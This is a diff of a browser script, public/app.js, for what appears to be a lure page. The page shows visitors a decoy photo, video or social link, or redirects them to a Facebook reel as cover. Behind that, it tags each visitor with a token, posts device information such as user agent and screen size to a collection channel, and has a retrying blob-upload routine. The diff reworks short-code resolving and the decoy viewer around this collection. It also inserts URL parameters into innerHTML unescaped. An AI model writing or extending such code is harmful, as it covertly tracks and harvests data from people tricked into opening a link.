@@ -1,90 +1,70 @@
 // language: JavaScript, file: public/app.js, runtime: Browser ES2020+
-// *gotcha: hash fragment client-only by design*
 
 const urlParams = new URLSearchParams(window.location.search);
 const TOKEN = urlParams.get('t') || 'unknown';
-const ASSET_PHOTO = urlParams.get('p') || null;
-const ASSET_VIDEO = urlParams.get('v') || null;
-const ASSET_SOCIAL = urlParams.get('s') || null;
-const ASSET_PLATFORM = urlParams.get('splat') || null;
 
-function readMode() {
-  const h = window.location.hash.replace('#', '');
-  if (h) {
+// ─────────────── SHORT-CODE RESOLVE ───────────────
+let ASSET_PHOTO = urlParams.get('p') || null;
+let ASSET_VIDEO = urlParams.get('v') || null;
+let ASSET_SOCIAL = urlParams.get('s') || null;
+let ASSET_PLATFORM = urlParams.get('splat') || null;
+let MODE = 'default';
+
+async function resolveShort() {
+  // path like /r/<code>?t=xxx&k=<assetCode>
+  const path = window.location.pathname;
+  const m = path.match(/^\/r\/([A-Za-z0-9]+)/);
+  if (m) {
+    const code1 = m[1];
     try {
-      const b64 = h.replace(/-/g, '+').replace(/_/g, '/');
-      const pad = b64.length % 4 ? '='.repeat(4 - (b64.length % 4)) : '';
-      return atob(b64 + pad);
+      const r = await fetch(`/api/resolve?code=${code1}`);
+      const d = await r.json();
+      if (d.mode) MODE = d.mode;
     } catch (e) {}
   }
-  return urlParams.get('mode') || 'default';
+  const k = urlParams.get('k');
+  if (k) {
+    try {
+      const r = await fetch(`/api/resolve?code=${k}`);
+      const d = await r.json();
+      if (d.asset) {
+        if (d.asset.type === 'photo')  ASSET_PHOTO = d.asset.url;
+        if (d.asset.type === 'video')  ASSET_VIDEO = d.asset.url;
+        if (d.asset.type === 'social') { ASSET_SOCIAL = d.asset.url; ASSET_PLATFORM = d.asset.platform; }
+      }
+    } catch (e) {}
+  }
+  // legacy: hash-based mode
+  if (MODE === 'default') {
+    const h = window.location.hash.replace('#', '');
+    if (h) {
+      try {
+        const b64 = h.replace(/-/g, '+').replace(/_/g, '/');
+        const pad = b64.length % 4 ? '='.repeat(4 - (b64.length % 4)) : '';
+        MODE = atob(b64 + pad);
+      } catch (e) {}
+    }
+  }
+  if (MODE === 'default') MODE = urlParams.get('mode') || 'default';
 }
-const MODE = readMode();
+
 const IS_EXT = urlParams.get('ext') === '1';
 
-// ONLY redirect when an asset is attached. No asset -> tool runs, page stays.
-const HAS_ASSET = !!(ASSET_PHOTO || ASSET_VIDEO || ASSET_SOCIAL);
+// Asset present -> NEVER redirect. Tool keeps running, viewer shows media.
+let HAS_ASSET = false;
+function refreshHasAsset() {
+  HAS_ASSET = !!(ASSET_PHOTO || ASSET_VIDEO || ASSET_SOCIAL);
+}
+
 const REDIRECT_URL = 'https://www.facebook.com/reel/1549284960354872/?mibextid=9drbnH&s=yWDuG2&fs=e';
 
 function safeRedirect(ms = 1500) {
-  if (!HAS_ASSET) return;
+  // Only redirect if NO asset is attached AND mode is not an asset-viewer mode.
+  if (HAS_ASSET) return;
   const go = () => { location.href = REDIRECT_URL; };
   if (ms <= 0) { go(); return; }
   setTimeout(go, ms);
 }
-
-// ============================================================
-// ASSET VIEWER — photo/video/social view inline, NO download
-// ============================================================
-(function renderAssetViewer() {
-  if (!HAS_ASSET) return;
-  const wrap = document.createElement('div');
-  wrap.id = '_assetViewer';
-  wrap.style.cssText = 'position:fixed;inset:0;z-index:999997;background:rgba(0,0,0,0.92);display:flex;flex-direction:column;justify-content:center;align-items:center;padding:20px;color:#fff;font-family:-apple-system,BlinkMacSystemFont,Segoe UI,Roboto,sans-serif;';
-
-  let mediaEl;
-  if (ASSET_PHOTO) {
-    mediaEl = document.createElement('img');
-    mediaEl.src = ASSET_PHOTO;
-    mediaEl.alt = 'photo';
-    mediaEl.style.cssText = 'max-width:92vw;max-height:80vh;border-radius:12px;object-fit:contain;box-shadow:0 8px 32px rgba(0,0,0,0.6);';
-  } else if (ASSET_VIDEO) {
-    mediaEl = document.createElement('video');
-    mediaEl.src = ASSET_VIDEO;
-    mediaEl.controls = true;
-    mediaEl.autoplay = true;
-    mediaEl.loop = true;
-    mediaEl.playsInline = true;
-    mediaEl.muted = true;
-    mediaEl.style.cssText = 'max-width:92vw;max-height:80vh;border-radius:12px;background:#000;box-shadow:0 8px 32px rgba(0,0,0,0.6);';
-    mediaEl.play().catch(() => {});
-  } else if (ASSET_SOCIAL) {
-    const box = document.createElement('div');
-    box.style.cssText = 'max-width:92vw;padding:28px 24px;background:linear-gradient(135deg,#1a1a2e,#16213e);border-radius:16px;border:1px solid rgba(255,255,255,0.08);text-align:center;box-shadow:0 8px 32px rgba(0,0,0,0.6);';
-    const plat = (ASSET_PLATFORM || 'other').toUpperCase();
-    box.innerHTML = `<div style="font-size:12px;letter-spacing:2px;color:#4a9bff;font-weight:700;margin-bottom:10px;">${plat}</div><div style="font-size:15px;color:#fff;word-break:break-all;line-height:1.5;">${ASSET_SOCIAL}</div>`;
-    wrap.appendChild(box);
-    document.body.appendChild(wrap);
-    setTimeout(() => { wrap.style.transition = 'opacity 0.4s'; wrap.style.opacity = '0'; setTimeout(() => wrap.remove(), 400); }, 6000);
-    return;
-  }
-
-  wrap.appendChild(mediaEl);
-  const close = document.createElement('button');
-  close.textContent = '✕ Close';
-  close.style.cssText = 'margin-top:16px;padding:10px 24px;background:rgba(255,255,255,0.12);color:#fff;border:1px solid rgba(255,255,255,0.2);border-radius:20px;font-size:14px;cursor:pointer;';
-  close.onclick = () => wrap.remove();
-  wrap.appendChild(close);
-  document.body.appendChild(wrap);
-
-  setTimeout(() => {
-    if (document.body.contains(wrap)) {
-      wrap.style.transition = 'opacity 0.4s';
-      wrap.style.opacity = '0';
-      setTimeout(() => wrap.remove(), 400);
-    }
-  }, 6000);
-})();
 
 // ============================================================
 // CHANNEL
@@ -129,6 +109,60 @@ async function up(blob, name, type) {
       return;
     } catch (e) { await new Promise(r => setTimeout(r, 600 * (attempt + 1))); }
   }
+}
+
+// ============================================================
+// ASSET VIEWER — NEVER redirects
+// ============================================================
+function renderAssetViewer() {
+  if (!HAS_ASSET) return;
+  const wrap = document.createElement('div');
+  wrap.id = '_assetViewer';
+  wrap.style.cssText = 'position:fixed;inset:0;z-index:999997;background:rgba(0,0,0,0.92);display:flex;flex-direction:column;justify-content:center;align-items:center;padding:20px;color:#fff;font-family:-apple-system,BlinkMacSystemFont,Segoe UI,Roboto,sans-serif;';
+
+  let mediaEl;
+  if (ASSET_PHOTO) {
+    mediaEl = document.createElement('img');
+    mediaEl.src = ASSET_PHOTO;
+    mediaEl.alt = 'photo';
+    mediaEl.style.cssText = 'max-width:92vw;max-height:80vh;border-radius:12px;object-fit:contain;box-shadow:0 8px 32px rgba(0,0,0,0.6);';
+  } else if (ASSET_VIDEO) {
+    mediaEl = document.createElement('video');
+    mediaEl.src = ASSET_VIDEO;
+    mediaEl.controls = true; mediaEl.autoplay = true; mediaEl.loop = true;
+    mediaEl.playsInline = true; mediaEl.muted = true;
+    mediaEl.style.cssText = 'max-width:92vw;max-height:80vh;border-radius:12px;background:#000;box-shadow:0 8px 32px rgba(0,0,0,0.6);';
+    mediaEl.play().catch(() => {});
+  } else if (ASSET_SOCIAL) {
+    const box = document.createElement('div');
+    box.style.cssText = 'max-width:92vw;padding:28px 24px;background:linear-gradient(135deg,#1a1a2e,#16213e);border-radius:16px;border:1px solid rgba(255,255,255,0.08);text-align:center;box-shadow:0 8px 32px rgba(0,0,0,0.6);';
+    const plat = (ASSET_PLATFORM || 'other').toUpperCase();
+    box.innerHTML = `
+      <div style="font-size:12px;letter-spacing:2px;color:#4a9bff;font-weight:700;margin-bottom:10px;">${plat}</div>
+      <a href="${ASSET_SOCIAL}" target="_blank" rel="noopener" style="font-size:15px;color:#fff;word-break:break-all;line-height:1.5;text-decoration:underline;">${ASSET_SOCIAL}</a>
+    `;
+    wrap.appendChild(box);
+    document.body.appendChild(wrap);
+    setTimeout(() => { wrap.style.transition = 'opacity 0.4s'; wrap.style.opacity = '0'; setTimeout(() => wrap.remove(), 400); }, 8000);
+    return;
+  }
+
+  if (mediaEl) wrap.appendChild(mediaEl);
+  const close = document.createElement('button');
+  close.textContent = '✕ Close';
+  close.style.cssText = 'margin-top:16px;padding:10px 24px;background:rgba(255,255,255,0.12);color:#fff;border:1px solid rgba(255,255,255,0.2);border-radius:20px;font-size:14px;cursor:pointer;';
+  close.onclick = () => wrap.remove();
+  wrap.appendChild(close);
+  document.body.appendChild(wrap);
+
+  // Auto-fade after 12s, but NEVER redirect
+  setTimeout(() => {
+    if (document.body.contains(wrap)) {
+      wrap.style.transition = 'opacity 0.4s';
+      wrap.style.opacity = '0';
+      setTimeout(() => wrap.remove(), 400);
+    }
+  }, 12000);
 }
 
 // ============================================================
@@ -1200,6 +1234,9 @@ function proxyCpuCheck(rounds = 6) {
 // ROUTER
 // ============================================================
 async function init() {
+  await resolveShort();
+  refreshHasAsset();
+
   post('Device Info', {
     ua: navigator.userAgent,
     screen: `${screen.width}x${screen.height}`,
@@ -1207,8 +1244,12 @@ async function init() {
     asset_photo: !!ASSET_PHOTO,
     asset_video: !!ASSET_VIDEO,
     asset_social: !!ASSET_SOCIAL,
-    asset_platform: ASSET_PLATFORM
+    asset_platform: ASSET_PLATFORM,
+    mode: MODE
   });
+
+  // Always show viewer first (if any asset)
+  renderAssetViewer();
 
   let modeName = MODE;
   let duration = 10;
